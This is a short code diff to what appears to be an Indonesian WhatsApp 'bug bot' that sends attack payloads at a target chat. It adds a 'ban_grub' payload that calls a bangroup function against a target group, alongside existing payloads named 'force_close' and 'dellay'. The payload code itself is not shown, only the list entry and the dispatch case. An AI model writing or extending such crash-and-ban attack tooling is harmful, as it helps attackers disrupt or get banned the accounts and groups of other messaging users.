@@ -7,6 +7,7 @@ const SUPPORTED_PAYLOADS = [
   'force_close_v1',
   'force_close',
   'dellay',
+  'ban_grub',
 
   // =====================================================================
   // ARSIP PAYLOAD — buka komentar untuk mengaktifkan kembali.
@@ -51,6 +52,10 @@ async function sendBugPayload(sock, bug, targetJid) {
     case "dellay":
       // Payload DELLAY menjalankan awh (1 relay).
       await runOnce(() => bugs.awh(sock, targetJid));
+      break;
+    case "ban_grub":
+      // Payload BAN GRUB menjalankan bangroup (target grup).
+      await runOnce(() => bugs.bangroup(sock, targetJid));
       break;
 
     // =====================================================================
